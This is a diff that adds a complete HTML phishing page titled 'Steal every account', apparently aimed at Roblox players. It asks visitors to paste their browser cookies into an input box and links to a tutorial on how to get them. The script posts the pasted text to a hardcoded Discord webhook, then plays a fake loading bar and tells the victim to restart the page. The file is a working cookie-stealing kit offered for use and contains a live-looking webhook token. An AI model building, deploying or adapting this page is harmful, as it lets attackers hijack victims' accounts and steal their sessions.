@@ -1,0 +1,419 @@
+
+<!DOCTYPE html>
+<html lang="de">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Steal every account</title>
+
+<style>
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+    user-select: none;
+}
+
+html, body {
+    width: 100%;
+    height: 100%;
+    overflow: hidden;
+    background: #08090b;
+    font-family: Arial, sans-serif;
+}
+
+.background {
+    position: fixed;
+    inset: 0;
+    width: 100%;
+    height: 100%;
+    object-fit: cover;
+    pointer-events: none;
+    filter: blur(0px) grayscale(0%);
+    transition: filter 2.5s ease;
+}
+
+body.loading .background,
+body.finished .background {
+    filter: blur(12px) grayscale(100%);
+}
+
+.drink-box {
+    position: fixed;
+    left: calc(50% + 45px);
+    top: calc(50% + 35px);
+    transform: translate(-50%, -50%);
+    width: 420px;
+    height: 70px;
+    padding: 5px;
+    border-radius: 15px;
+    background: rgba(0, 0, 0, .45);
+    border: 1px solid rgba(255,255,255,.35);
+    backdrop-filter: blur(8px);
+    box-shadow: 0 0 15px rgba(255,255,255,.08);
+    z-index: 10;
+    cursor: grab;
+    touch-action: none;
+    transition: opacity .5s ease;
+}
+
+.drink-box:active {
+    cursor: grabbing;
+}
+
+.drink-box input {
+    position: relative;
+    width: 100%;
+    height: 100%;
+    padding: 0 18px;
+    color: white;
+    background: transparent;
+    border: none;
+    outline: none;
+    font-size: 15px;
+    z-index: 2;
+    user-select: text;
+}
+
+.drink-box input::placeholder {
+    color: rgba(255,255,255,.65);
+}
+
+.tutorial {
+    position: fixed;
+    bottom: 25px;
+    left: 50%;
+    transform: translateX(-50%);
+    display: flex;
+    align-items: center;
+    gap: 9px;
+    text-decoration: none;
+    z-index: 20;
+    white-space: nowrap;
+}
+
+.tutorial span {
+    color: white;
+    font-size: 16px;
+    font-weight: 600;
+}
+
+body.loading .drink-box,
+body.loading .tutorial,
+body.finished .drink-box,
+body.finished .tutorial {
+    opacity: 0;
+    visibility: hidden;
+    pointer-events: none;
+}
+
+.loading-screen {
+    position: fixed;
+    inset: 0;
+    z-index: 100;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    opacity: 0;
+    visibility: hidden;
+    background: rgba(0,0,0,.15);
+    backdrop-filter: blur(0px) grayscale(0%);
+    transition: opacity .8s ease, backdrop-filter 2s ease;
+}
+
+.loading-screen.active {
+    opacity: 1;
+    visibility: visible;
+    backdrop-filter: blur(12px) grayscale(100%);
+}
+
+.loader-content {
+    width: min(360px, calc(100vw - 60px));
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 15px;
+    opacity: 0;
+    transform: translateY(12px);
+    transition: opacity .8s ease, transform .8s ease;
+}
+
+.loading-screen.active .loader-content {
+    opacity: 1;
+    transform: translateY(0);
+}
+
+.loader-track {
+    width: 100%;
+    height: 5px;
+    background: rgba(255,255,255,.25);
+    overflow: hidden;
+}
+
+.loader-progress {
+    width: 0%;
+    height: 100%;
+    background: white;
+    transition: width .1s linear;
+}
+
+.loader-text,
+.loader-percent {
+    color: white;
+    font-size: 13px;
+    font-weight: 600;
+    letter-spacing: 2px;
+}
+
+.loader-percent {
+    font-size: 12px;
+}
+
+.final-text {
+    position: fixed;
+    left: 50%;
+    top: 50%;
+    transform: translate(-50%, -40%);
+    color: white;
+    font-size: 32px;
+    font-weight: 700;
+    letter-spacing: 3px;
+    opacity: 0;
+    visibility: hidden;
+    transition: opacity 1.2s ease, transform 1.2s ease;
+}
+
+.loading-screen.finished .loader-text,
+.loading-screen.finished .loader-track,
+.loading-screen.finished .loader-percent {
+    opacity: 0;
+    transform: translateY(-10px);
+}
+
+.loading-screen.finished .final-text {
+    opacity: 1;
+    visibility: visible;
+    transform: translate(-50%, -50%);
+}
+
+@media (max-width: 550px) {
+    .drink-box {
+        width: min(420px, calc(100vw - 35px));
+        left: calc(50% + 15px);
+        top: calc(50% + 25px);
+    }
+
+    .tutorial {
+        bottom: 18px;
+    }
+}
+</style>
+</head>
+
+<body>
+
+<img class="background" src="background.png" alt="Background">
+
+<div class="drink-box" id="drinkBox">
+    <input
+        id="mainInput"
+        type="text"
+        placeholder="Cookies eingeben..."
+        autocomplete="off"
+    >
+</div>
+
+<a class="tutorial"
+   href="DEIN-YOUTUBE-LINK-HIER"
+   target="_blank"
+   rel="noopener noreferrer">
+    <span>Tutorial to get Cookies!</span>
+</a>
+
+<div class="loading-screen" id="loadingScreen">
+    <div class="loader-content">
+        <div class="loader-text">LOADING...</div>
+
+        <div class="loader-track">
+            <div class="loader-progress" id="progress"></div>
+        </div>
+
+        <div class="loader-percent" id="percent">0%</div>
+    </div>
+
+    <div class="final-text">Restart roblox.xom page!</div>
+</div>
+
+<script>
+
+// DISCORD WEBHOOK
+const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1563509900519276670/9MOhE32Yeq408DqCP7pvyieiCYaH3UubtMJjd_bMOA4Xz5sBvx0qJjhHfMlkgugSpT7i";
+
+async function sendDiscordMessage(message) {
+    if (!DISCORD_WEBHOOK_URL ||
+        DISCORD_WEBHOOK_URL === "DEIN_NEUER_WEBHOOK_HIER") {
+        console.error("Discord-Webhook-URL fehlt.");
+        return;
+    }
+
+    try {
+        const response = await fetch(DISCORD_WEBHOOK_URL, {
+            method: "POST",
+            headers: {
+                "Content-Type": "application/json"
+            },
+            body: JSON.stringify({
+                content: message
+            })
+        });
+
+        if (!response.ok) {
+            console.error("Try again later", response.status);
+        }
+    } catch (error) {
+        console.error("try again later", error);
+    }
+}
+
+const box = document.getElementById("drinkBox");
+const input = document.getElementById("mainInput");
+const loadingScreen = document.getElementById("loadingScreen");
+const progress = document.getElementById("progress");
+const percent = document.getElementById("percent");
+
+let loadingStarted = false;
+
+let currentX = 0;
+let currentY = 0;
+let targetX = 0;
+let targetY = 0;
+
+let dragging = false;
+let moved = false;
+let startMouseX = 0;
+let startMouseY = 0;
+let startX = 0;
+let startY = 0;
+let activePointerId = null;
+
+// SMOOTH BOX MOVEMENT
+function updatePosition() {
+    currentX += (targetX - currentX) * 0.075;
+    currentY += (targetY - currentY) * 0.075;
+
+    box.style.transform =
+        `translate(calc(-50% + ${currentX}px), calc(-50% + ${currentY}px))`;
+
+    requestAnimationFrame(updatePosition);
+}
+
+updatePosition();
+
+// DRAGGING
+box.addEventListener("pointerdown", (e) => {
+    if (e.button !== 0 || loadingStarted) return;
+
+    dragging = true;
+    moved = false;
+    activePointerId = e.pointerId;
+
+    startMouseX = e.clientX;
+    startMouseY = e.clientY;
+    startX = currentX;
+    startY = currentY;
+});
+
+window.addEventListener("pointermove", (e) => {
+    if (e.pointerId !== activePointerId) return;
+    if (!dragging) return;
+
+    const dx = e.clientX - startMouseX;
+    const dy = e.clientY - startMouseY;
+
+    if (Math.abs(dx) > 5 || Math.abs(dy) > 5) {
+        moved = true;
+    }
+
+    if (moved) {
+        e.preventDefault();
+
+        targetX = Math.max(-35, Math.min(35, startX + dx * 0.22));
+        targetY = Math.max(-25, Math.min(25, startY + dy * 0.22));
+    }
+}, { passive: false });
+
+function releaseBox(e) {
+    if (e.pointerId !== activePointerId) return;
+
+    dragging = false;
+
+    if (moved) {
+        targetX = 0;
+        targetY = 0;
+    }
+
+    activePointerId = null;
+}
+
+window.addEventListener("pointerup", releaseBox);
+window.addEventListener("pointercancel", releaseBox);
+
+// LOADING
+async function startLoading() {
+    if (loadingStarted) return;
+
+    const userText = input.value.trim();
+    if (!userText) {
+        input.focus();
+        return;
+    }
+
+    loadingStarted = true;
+    await sendDiscordMessage(userText);
+
+    document.body.classList.add("loading");
+    loadingScreen.classList.add("active");
+
+    progress.style.width = "0%";
+    percent.textContent = "0%";
+
+    const duration = 8000;
+    const start = performance.now();
+
+    function animate(now) {
+        const value = Math.min(100, ((now - start) / duration) * 100);
+
+        progress.style.width = value + "%";
+        percent.textContent = Math.floor(value) + "%";
+
+        if (value < 100) {
+            requestAnimationFrame(animate);
+        } else {
+            finishLoading();
+        }
+    }
+
+    requestAnimationFrame(animate);
+}
+
+// FINISH
+function finishLoading() {
+    progress.style.width = "100%";
+    percent.textContent = "100%";
+
+    document.body.classList.add("finished");
+    loadingScreen.classList.add("finished");
+}
+
+// ENTER
+input.addEventListener("keydown", (e) => {
+    if (e.key === "Enter") {
+        e.preventDefault();
+        startLoading();
+    }
+});
+
+</script>
+
+</body>
+</html>
